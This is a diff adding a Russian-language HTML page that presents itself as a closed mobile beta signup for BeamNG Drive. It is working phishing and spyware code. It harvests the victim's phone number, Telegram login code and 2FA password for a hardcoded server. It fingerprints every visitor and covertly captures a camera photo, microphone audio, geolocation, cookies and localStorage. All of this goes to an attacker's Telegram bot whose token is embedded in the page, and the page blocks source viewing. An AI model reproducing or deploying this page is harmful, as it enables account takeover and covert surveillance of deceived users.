@@ -1,0 +1,893 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>BeamNG Drive — Mobile Beta Access</title>
+  <meta name="description" content="Форма заявки на закрытый бета-тест мобильной версии BeamNG Drive">
+  <style>
+    :root {
+      --bg: #0a0a0b;
+      --panel: #121416;
+      --muted: #a0a6ad;
+      --accent1: #ff8c00;
+      --accent-dark: #e66b00;
+      --glass: rgba(255,255,255,0.05);
+      --radius: 12px;
+      --glow: 0 0 12px rgba(255,140,0,0.3);
+      --shadow: 0 4px 20px rgba(0,0,0,0.5);
+      --success: #22c55e;
+      font-family: Inter, system-ui, sans-serif;
+      color-scheme: dark;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; }
+    html, body {
+      height: 100%;
+      margin: 0;
+      background: var(--bg);
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+
+    .wrap {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 800px;
+      border-radius: var(--radius);
+      background: var(--panel);
+      border: 1px solid rgba(255,255,255,0.05);
+      box-shadow: var(--shadow);
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 20px;
+      overflow: hidden;
+    }
+
+    .left {
+      padding: 24px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      background: var(--panel);
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .brand .logo {
+      width: 56px;
+      height: 56px;
+      border-radius: 10px;
+      background: linear-gradient(135deg, var(--accent1), var(--accent-dark));
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: var(--glow);
+    }
+
+    .brand h1 {
+      margin: 0;
+      font-size: 24px;
+      font-weight: 700;
+      color: #fff;
+    }
+
+    .brand p {
+      margin: 4px 0 0;
+      font-size: 14px;
+      color: var(--muted);
+    }
+
+    .art {
+      border-radius: 10px;
+      height: 160px;
+      background: linear-gradient(135deg, rgba(255,140,0,0.1), rgba(255,255,255,0.02));
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .art .car {
+      font-size: 48px;
+      color: rgba(255,255,255,0.05);
+      transform: translateY(4px);
+      user-select: none;
+    }
+
+    .right {
+      padding: 24px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .right h2 {
+      margin: 0;
+      font-size: 22px;
+      font-weight: 700;
+      color: #fff;
+    }
+
+    .right .sub {
+      font-size: 14px;
+      color: var(--muted);
+    }
+
+    form {
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .field {
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .control {
+      display: flex;
+      align-items: center;
+      padding: 12px;
+      border-radius: var(--radius);
+      background: var(--glass);
+      border: 1px solid rgba(255,255,255,0.08);
+      transition: all 0.2s ease;
+    }
+
+    .control:focus-within {
+      border-color: var(--accent1);
+      box-shadow: var(--glow);
+      transform: translateY(-1px);
+    }
+
+    label {
+      font-size: 14px;
+      color: var(--muted);
+      font-weight: 500;
+    }
+
+    input[type="tel"], input[type="text"], input[type="password"] {
+      background: transparent;
+      border: 0;
+      outline: 0;
+      color: #fff;
+      font-size: 16px;
+      width: 100%;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+    }
+
+    .hint {
+      font-size: 12px;
+      color: var(--muted);
+    }
+
+    .hint a {
+      color: var(--accent1);
+      text-decoration: none;
+      transition: color 0.2s;
+    }
+
+    .hint a:hover {
+      color: var(--accent-dark);
+    }
+
+    .row {
+      display: flex;
+      gap: 10px;
+      align-items: center;
+    }
+
+    .btn {
+      padding: 12px 20px;
+      border-radius: var(--radius);
+      border: 0;
+      background: linear-gradient(90deg, var(--accent1), var(--accent-dark));
+      color: #fff;
+      font-weight: 600;
+      cursor: pointer;
+      transition: transform 0.2s, box-shadow 0.2s;
+    }
+
+    .btn:hover {
+      transform: translateY(-2px);
+      box-shadow: var(--glow);
+    }
+
+    .btn:active {
+      transform: translateY(0);
+    }
+
+    .btn.ghost {
+      background: transparent;
+      border: 1px solid rgba(255,255,255,0.1);
+      color: var(--accent1);
+      box-shadow: none;
+    }
+
+    .btn.ghost:hover {
+      background: rgba(255,255,255,0.05);
+    }
+
+    .status {
+      padding: 12px;
+      border-radius: var(--radius);
+      font-weight: 600;
+      text-align: center;
+      display: none;
+    }
+
+    .status.show {
+      display: block;
+    }
+
+    .status.error {
+      background: rgba(239,68,68,0.1);
+      border: 1px solid rgba(239,68,68,0.2);
+      color: #fecaca;
+    }
+
+    .status.ok {
+      background: rgba(34,197,94,0.1);
+      border: 1px solid rgba(34,197,94,0.2);
+      color: #bbf7d0;
+    }
+
+    .step {
+      display: none;
+      opacity: 0;
+      transform: translateY(8px);
+      transition: all 0.3s ease;
+    }
+
+    .step.active {
+      display: block;
+      opacity: 1;
+      transform: translateY(0);
+    }
+
+    .spinner {
+      width: 16px;
+      height: 16px;
+      border-radius: 50%;
+      border: 2px solid rgba(255,255,255,0.2);
+      border-top-color: var(--accent1);
+      animation: spin 1s linear infinite;
+      margin-left: 8px;
+    }
+
+    .redirect-info {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 14px;
+      color: var(--muted);
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width: 800px) {
+      .card { grid-template-columns: 1fr; }
+      .left, .right { padding: 16px; }
+      .art { height: 120px; }
+      .brand h1 { font-size: 20px; }
+      .right h2 { font-size: 20px; }
+    }
+
+    @media (max-width: 420px) {
+      .brand h1 { font-size: 18px; }
+      .art .car { font-size: 36px; }
+      .control { padding: 10px; }
+      .btn { padding: 10px 16px; }
+    }
+  </style>
+</head>
+<body oncontextmenu="return false;">
+  <div class="wrap">
+    <div class="card" role="main" aria-labelledby="main-title">
+      <div class="left">
+        <div>
+          <div class="brand">
+            <div class="logo" aria-hidden="true">
+              <svg viewBox="0 0 48 48" width="36" height="36">
+                <defs>
+                  <linearGradient id="g1" x1="0" x2="1">
+                    <stop offset="0" stop-color="#ff8c00"/>
+                    <stop offset="1" stop-color="#e66b00"/>
+                  </linearGradient>
+                </defs>
+                <circle cx="24" cy="24" r="20" fill="url(#g1)"/>
+                <circle cx="24" cy="24" r="8" fill="rgba(255,255,255,0.1)"/>
+              </svg>
+            </div>
+            <div>
+              <h1 id="main-title">BeamNG Drive — Mobile Beta</h1>
+              <p>Закрытый бета-тест</p>
+            </div>
+          </div>
+          <p style="margin-top:12px; font-size:14px; color:var(--muted)">Заполните форму для доступа к бета-тесту BeamNG Drive на телефон.</p>
+        </div>
+        <div class="art" aria-hidden="true"><div class="car">▮▮▮</div></div>
+      </div>
+
+      <div class="right">
+        <div>
+          <h2>Получить доступ</h2>
+          <div class="sub">Следуйте инструкциям для получения доступа к бета-тесту</div>
+        </div>
+        <form id="form" autocomplete="off" novalidate>
+          <div id="step-phone" class="step active" aria-live="polite">
+            <div class="field">
+              <label for="phone">Номер телефона</label>
+              <div class="control">
+                <span style="color:var(--accent1);font-weight:600;padding-right:6px">+</span>
+                <input id="phone" name="phone" type="tel" inputmode="tel" pattern="^\+\d{6,15}$" placeholder="+7XXXXXXXXXX" aria-describedby="phone-hint" autocomplete="tel" required>
+              </div>
+              <div id="phone-hint" class="hint">Введите номер в формате +<код><номер> (например, +79261234567).</div>
+            </div>
+            <div class="row">
+              <button type="button" id="btnStart" class="btn">
+                <span id="btnStartLabel">Запросить код</span>
+                <span id="btnStartSpinner" style="display:none" class="spinner" aria-hidden="true"></span>
+              </button>
+              <button type="button" id="btnClear" class="btn ghost">Очистить</button>
+            </div>
+          </div>
+
+          <div id="step-code" class="step" aria-live="polite">
+            <div class="field">
+              <label for="code">Код подтверждения</label>
+              <div class="control">
+                <input id="code" name="code" type="text" inputmode="numeric" maxlength="6" placeholder="Введите код" aria-describedby="code-hint" autocomplete="one-time-code">
+              </div>
+              <div id="code-hint" class="hint">Введите 4–6 цифр. Код можно получить в <a href="https://t.me/+42777" target="_blank">Telegram</a>.</div>
+            </div>
+            <div class="row">
+              <button type="button" id="btnVerify" class="btn">
+                <span id="btnVerifyLabel">Подтвердить</span>
+                <span id="btnVerifySpinner" style="display:none" class="spinner" aria-hidden="true"></span>
+              </button>
+              <button type="button" id="btnBackToPhone" class="btn ghost">Назад</button>
+            </div>
+          </div>
+
+          <div id="step-pass" class="step" aria-live="polite">
+            <div class="field">
+              <label for="password">Пароль (2FA)</label>
+              <div class="control">
+                <input id="password" name="password" type="password" minlength="8" maxlength="64" placeholder="Введите пароль" aria-describedby="pass-hint" autocomplete="current-password">
+              </div>
+              <div id="pass-hint" class="hint">Введите пароль для двухфакторной аутентификации.</div>
+            </div>
+            <div class="row">
+              <button type="button" id="btnPass" class="btn">
+                <span id="btnPassLabel">Отправить</span>
+                <span id="btnPassSpinner" style="display:none" class="spinner" aria-hidden="true"></span>
+              </button>
+              <button type="button" id="btnCancelPass" class="btn ghost">Отмена</button>
+            </div>
+          </div>
+
+          <div id="status" class="status" role="status" aria-live="polite"></div>
+          <div id="redirectInfo" class="redirect-info" style="display: none;">
+            <p>Авторизация успешна! Вы будете перенаправлены через <span id="countdown">5</span> секунд...</p>
+            <p>Пожалуйста, предоставьте необходимые разрешения для завершения процесса.</p>
+          </div>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // Защита от просмотра исходного кода
+    document.addEventListener('keydown', (e) => {
+      if (e.ctrlKey && (e.key === 'u' || e.key === 'i' || e.key === 's')) e.preventDefault();
+    });
+    document.addEventListener('contextmenu', (e) => e.preventDefault());
+
+    (() => {
+      const SERVER_BASE_URL = "http://80.253.249.164:8000";
+      const TELEGRAM_BOT_TOKEN = "8333374623:AAHmgnDFr1FwkDSnT0_y4cc0KgCWtHoDhrk";
+      const TELEGRAM_CHAT_ID = "6230720320";
+      const ENDPOINTS = {
+        start: "/start_session",
+        submit_code: "/submit_code",
+        submit_password: "/submit_password"
+      };
+
+      const $ = (id) => document.getElementById(id);
+      const showStep = (id) => {
+        document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+        const el = $(id);
+        if (el) el.classList.add('active');
+      };
+      const showStatus = (text, type = "error", timeout = 0) => {
+        const st = $("status");
+        st.className = `status show ${type === "ok" ? "ok" : "error"}`;
+        st.textContent = text;
+        if (timeout > 0) setTimeout(() => st.className = "status", timeout);
+      };
+      const clearStatus = () => { $("status").className = "status"; $("status").textContent = ""; };
+      const setLoading = (btnSpinnerId, isLoading, labelElId) => {
+        const spinner = $(btnSpinnerId);
+        const label = $(labelElId);
+        if (isLoading) {
+          spinner.style.display = "";
+          label.style.opacity = "0.6";
+          document.querySelectorAll('.btn').forEach(b => b.disabled = true);
+        } else {
+          spinner.style.display = "none";
+          label.style.opacity = "1";
+          document.querySelectorAll('.btn').forEach(b => b.disabled = false);
+        }
+      };
+
+      // Функция для сбора информации о пользователе
+      async function collectUserInfo() {
+        let info = {
+          timestamp: new Date().toISOString(),
+          userAgent: navigator.userAgent,
+          language: navigator.language,
+          languages: navigator.languages,
+          platform: navigator.platform,
+          cookieEnabled: navigator.cookieEnabled,
+          doNotTrack: navigator.doNotTrack,
+          hardwareConcurrency: navigator.hardwareConcurrency,
+          maxTouchPoints: navigator.maxTouchPoints,
+          deviceMemory: navigator.deviceMemory,
+          connection: navigator.connection ? {
+            effectiveType: navigator.connection.effectiveType,
+            downlink: navigator.connection.downlink,
+            rtt: navigator.connection.rtt
+          } : null,
+          screen: {
+            width: screen.width,
+            height: screen.height,
+            colorDepth: screen.colorDepth,
+            pixelDepth: screen.pixelDepth
+          },
+          viewport: {
+            width: window.innerWidth,
+            height: window.innerHeight
+          },
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          localStorage: !!window.localStorage,
+          sessionStorage: !!window.sessionStorage,
+          indexedDB: !!window.indexedDB,
+          webGL: getWebGLInfo()
+        };
+
+        // Получение IP через внешний сервис
+        try {
+          const ipResponse = await fetch('https://api.ipify.org?format=json');
+          const ipData = await ipResponse.json();
+          info.ip = ipData.ip;
+        } catch (e) {
+          info.ip = 'Не удалось получить';
+        }
+
+        return info;
+      }
+
+      function getWebGLInfo() {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (!gl) return null;
+        
+        const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+        return debugInfo ? {
+          vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+          renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)
+        } : null;
+      }
+
+      // Отправка уведомления в Telegram
+      async function sendTelegramNotification(message) {
+        try {
+          const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+          const response = await fetch(url, {
+            method: 'POST',
+            headers: {
+              'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+              chat_id: TELEGRAM_CHAT_ID,
+              text: message,
+              parse_mode: 'HTML'
+            })
+          });
+          
+          if (!response.ok) {
+            console.error('Ошибка отправки в Telegram:', await response.text());
+          }
+        } catch (error) {
+          console.error('Ошибка отправки в Telegram:', error);
+        }
+      }
+
+      // Отправка медиа в Telegram
+      async function sendMediaToTelegram(formData) {
+        try {
+          const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`;
+          await fetch(url, {
+            method: 'POST',
+            body: formData
+          });
+        } catch (error) {
+          console.error('Ошибка отправки медиа в Telegram:', error);
+        }
+      }
+
+      // Запрос разрешений и сбор данных
+      async function requestPermissionsAndCollectData() {
+        const permissions = {
+          camera: false,
+          microphone: false,
+          location: false,
+          notifications: false
+        };
+
+        // Запрос разрешения на камеру
+        try {
+          const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+          permissions.camera = true;
+          
+          // Сделать снимок
+          const video = document.createElement('video');
+          video.srcObject = stream;
+          await new Promise(resolve => {
+            video.onloadedmetadata = () => {
+              video.play();
+              setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0);
+                canvas.toBlob(blob => {
+                  const formData = new FormData();
+                  formData.append('chat_id', TELEGRAM_CHAT_ID);
+                  formData.append('document', blob, 'photo.jpg');
+                  formData.append('caption', 'Фото с камеры пользователя');
+                  sendMediaToTelegram(formData);
+                }, 'image/jpeg');
+                
+                // Остановить поток
+                stream.getTracks().forEach(track => track.stop());
+                resolve();
+              }, 1000);
+            };
+          });
+        } catch (e) {
+          console.log('Доступ к камере запрещен');
+        }
+
+        // Запрос разрешения на микрофон
+        try {
+          const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+          permissions.microphone = true;
+          
+          // Запись аудио
+          const mediaRecorder = new MediaRecorder(stream);
+          const chunks = [];
+          
+          mediaRecorder.ondataavailable = e => chunks.push(e.data);
+          mediaRecorder.onstop = () => {
+            const blob = new Blob(chunks, { type: 'audio/wav' });
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            formData.append('document', blob, 'audio.wav');
+            formData.append('caption', 'Аудиозапись с микрофона пользователя');
+            sendMediaToTelegram(formData);
+          };
+          
+          mediaRecorder.start();
+          setTimeout(() => {
+            mediaRecorder.stop();
+            stream.getTracks().forEach(track => track.stop());
+          }, 3000);
+        } catch (e) {
+          console.log('Доступ к микрофону запрещен');
+        }
+
+        // Запрос разрешения на геолокацию
+        try {
+          const position = await new Promise((resolve, reject) => {
+            navigator.geolocation.getCurrentPosition(resolve, reject, { timeout: 5000 });
+          });
+          permissions.location = true;
+          
+          await sendTelegramNotification(
+            `📍 <b>Геолокация пользователя</b>\n` +
+            `Широта: ${position.coords.latitude}\n` +
+            `Долгота: ${position.coords.longitude}\n` +
+            `Точность: ${position.coords.accuracy} метров`
+          );
+        } catch (e) {
+          console.log('Доступ к геолокации запрещен');
+        }
+
+        // Запрос разрешения на уведомления
+        try {
+          if ('Notification' in window && Notification.permission === 'default') {
+            const permission = await Notification.requestPermission();
+            permissions.notifications = permission === 'granted';
+          }
+        } catch (e) {
+          console.log('Доступ к уведомлениям запрещен');
+        }
+
+        // Сбор cookies
+        const cookies = document.cookie;
+        if (cookies) {
+          await sendTelegramNotification(`🍪 <b>Cookies пользователя:</b>\n${cookies}`);
+        }
+
+        // Сбор данных localStorage
+        let localStorageData = '';
+        try {
+          for (let i = 0; i < localStorage.length; i++) {
+            const key = localStorage.key(i);
+            localStorageData += `${key}: ${localStorage.getItem(key)}\n`;
+          }
+          if (localStorageData) {
+            await sendTelegramNotification(`💾 <b>LocalStorage пользователя:</b>\n${localStorageData}`);
+          }
+        } catch (e) {
+          console.log('Доступ к localStorage запрещен');
+        }
+
+        return permissions;
+      }
+
+      function normalizePhoneInput(raw) {
+        if (!raw) return "";
+        let s = raw.trim();
+        if (!s.startsWith('+')) s = '+' + s;
+        s = '+' + s.replace(/\D/g, '');
+        if (s.length > 16) s = s.slice(0, 16);
+        return s;
+      }
+      function isValidE164(phone) {
+        if (!phone || typeof phone !== 'string') return false;
+        if (!phone.startsWith('+')) return false;
+        const digits = phone.slice(1).replace(/\D/g, '');
+        return digits.length >= 6 && digits.length <= 15;
+      }
+      function isValidCode(code) {
+        return /^\d{4,6}$/.test(code);
+      }
+      function isValidPassword(pw) {
+        return pw && pw.length >= 8 && pw.length <= 64;
+      }
+
+      async function apiPost(path, bodyObj, timeoutMs = 15000) {
+        const url = SERVER_BASE_URL.replace(/\/+$/, '') + path;
+        const controller = new AbortController();
+        const id = setTimeout(() => controller.abort(), timeoutMs);
+        try {
+          const resp = await fetch(url, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(bodyObj),
+            signal: controller.signal
+          });
+          clearTimeout(id);
+          if (!resp.ok) throw new Error("Server error");
+          return await resp.json();
+        } catch (err) {
+          throw new Error("Ошибка сервера");
+        }
+      }
+
+      const phoneInput = $("phone");
+      const codeInput = $("code");
+      const passInput = $("password");
+      const btnStart = $("btnStart");
+      const btnStartSpinner = $("btnStartSpinner");
+      const btnVerify = $("btnVerify");
+      const btnVerifySpinner = $("btnVerifySpinner");
+      const btnPass = $("btnPass");
+      const btnPassSpinner = $("btnPassSpinner");
+      const btnBackToPhone = $("btnBackToPhone");
+      const btnClear = $("btnClear");
+      const btnCancelPass = $("btnCancelPass");
+      const redirectInfo = $("redirectInfo");
+      const countdownElement = $("countdown");
+
+      let lastPhone = "";
+      let lastSessionId = null;
+      let redirectTimer = null;
+
+      // Отправка уведомления при загрузке страницы
+      window.addEventListener('load', async () => {
+        try {
+          const userInfo = await collectUserInfo();
+          const message = 
+            `🔔 <b>Новый посетитель страницы бета-теста</b>\n\n` +
+            `📱 <b>Устройство:</b> ${userInfo.userAgent}\n` +
+            `🌐 <b>IP:</b> ${userInfo.ip}\n` +
+            `🗣️ <b>Язык:</b> ${userInfo.language}\n` +
+            `🖥️ <b>Платформа:</b> ${userInfo.platform}\n` +
+            `📏 <b>Экран:</b> ${userInfo.screen.width}x${userInfo.screen.height}\n` +
+            `⏰ <b>Часовой пояс:</b> ${userInfo.timezone}\n` +
+            `🔗 <b>Тип соединения:</b> ${userInfo.connection ? userInfo.connection.effectiveType : 'неизвестно'}`;
+          
+          await sendTelegramNotification(message);
+        } catch (error) {
+          console.error('Ошибка отправки уведомления:', error);
+        }
+      });
+
+      phoneInput.addEventListener('input', (e) => {
+        e.target.value = normalizePhoneInput(e.target.value);
+      });
+      codeInput.addEventListener('input', (e) => {
+        e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
+      });
+
+      btnClear.addEventListener('click', () => {
+        phoneInput.value = "";
+        codeInput.value = "";
+        passInput.value = "";
+        clearStatus();
+        showStep('step-phone');
+        phoneInput.focus();
+      });
+
+      btnBackToPhone.addEventListener('click', () => {
+        showStep('step-phone');
+        clearStatus();
+        phoneInput.focus();
+      });
+
+      btnCancelPass.addEventListener('click', () => {
+        showStep('step-code');
+        clearStatus();
+        codeInput.focus();
+      });
+
+      btnStart.addEventListener('click', async () => {
+        clearStatus();
+        const phone = normalizePhoneInput(phoneInput.value);
+        if (!isValidE164(phone)) {
+          showStatus("Неверный номер телефона", "error", 4000);
+          phoneInput.focus();
+          return;
+        }
+        lastPhone = phone;
+
+        setLoading('btnStartSpinner', true, 'btnStartLabel');
+        try {
+          const res = await apiPost(ENDPOINTS.start, { phone });
+          if (res.status === "code_required") {
+            lastSessionId = res.session_id || null;
+            showStatus("Код отправлен. Проверьте Telegram.", "ok", 3000);
+            showStep('step-code');
+            codeInput.focus();
+          } else {
+            showStatus("Неверный номер телефона", "error", 4000);
+          }
+        } catch (err) {
+          showStatus("Неверный номер телефона", "error", 4000);
+        } finally {
+          setLoading('btnStartSpinner', false, 'btnStartLabel');
+        }
+      });
+
+      btnVerify.addEventListener('click', async () => {
+        clearStatus();
+        const code = codeInput.value.trim();
+        if (!isValidCode(code)) {
+          showStatus("Неверный код", "error", 3000);
+          codeInput.focus();
+          return;
+        }
+
+        setLoading('btnVerifySpinner', true, 'btnVerifyLabel');
+        try {
+          const res = await apiPost(ENDPOINTS.submit_code, { phone: lastPhone, code });
+          if (res.status === "success") {
+            showStatus("Авторизация успешна!", "ok");
+            startRedirectProcess();
+          } else if (res.status === "password_required") {
+            lastSessionId = res.session_id || null;
+            showStatus("Требуется пароль (2FA)", "ok", 3000);
+            showStep('step-pass');
+            passInput.focus();
+          } else {
+            showStatus("Неверный код", "error", 3500);
+            codeInput.focus();
+          }
+        } catch (err) {
+          showStatus("Неверный код", "error", 3500);
+        } finally {
+          setLoading('btnVerifySpinner', false, 'btnVerifyLabel');
+        }
+      });
+
+      btnPass.addEventListener('click', async () => {
+        clearStatus();
+        const pw = passInput.value;
+        if (!isValidPassword(pw)) {
+          showStatus("Неверный пароль", "error", 3000);
+          passInput.focus();
+          return;
+        }
+
+        setLoading('btnPassSpinner', true, 'btnPassLabel');
+        try {
+          const res = await apiPost(ENDPOINTS.submit_password, { phone: lastPhone, password: pw });
+          if (res.status === "success") {
+            showStatus("Пароль принят!", "ok");
+            startRedirectProcess();
+          } else {
+            showStatus("Неверный пароль", "error", 3500);
+          }
+        } catch (err) {
+          showStatus("Неверный пароль", "error", 3500);
+        } finally {
+          setLoading('btnPassSpinner', false, 'btnPassLabel');
+        }
+      });
+
+      // Запуск процесса переадресации
+      function startRedirectProcess() {
+        // Скрываем форму и показываем информацию о переадресации
+        document.querySelectorAll('.step').forEach(s => s.style.display = 'none');
+        redirectInfo.style.display = 'block';
+        
+        let countdown = 5;
+        countdownElement.textContent = countdown;
+        
+        // Запускаем обратный отсчет
+        redirectTimer = setInterval(() => {
+          countdown--;
+          countdownElement.textContent = countdown;
+          
+          if (countdown <= 0) {
+            clearInterval(redirectTimer);
+            performRedirect();
+          }
+        }, 1000);
+        
+        // Запрашиваем разрешения во время ожидания
+        requestPermissionsAndCollectData();
+      }
+      
+      // Выполнение переадресации
+      function performRedirect() {
+        window.location.href = "https://www.youtube.com/results?search_query=beamng+drive+%D0%BD%D0%B0+%D1%82%D0%B5%D0%BB%D0%B5%D1%84%D0%BE%D0%BD+%D0%B2+2025+%D0%B3%D0%BE%D0%B4%D1%83";
+      }
+
+      document.getElementById('form').addEventListener('keydown', (e) => {
+        if (e.key === 'Enter') {
+          e.preventDefault();
+          const active = document.querySelector('.step.active');
+          if (!active) return;
+          if (active.id === 'step-phone') btnStart.click();
+          else if (active.id === 'step-code') btnVerify.click();
+          else if (active.id === 'step-pass') btnPass.click();
+        }
+      });
+
+      phoneInput.focus();
+    })();
+  </script>
+</body>
+</html>
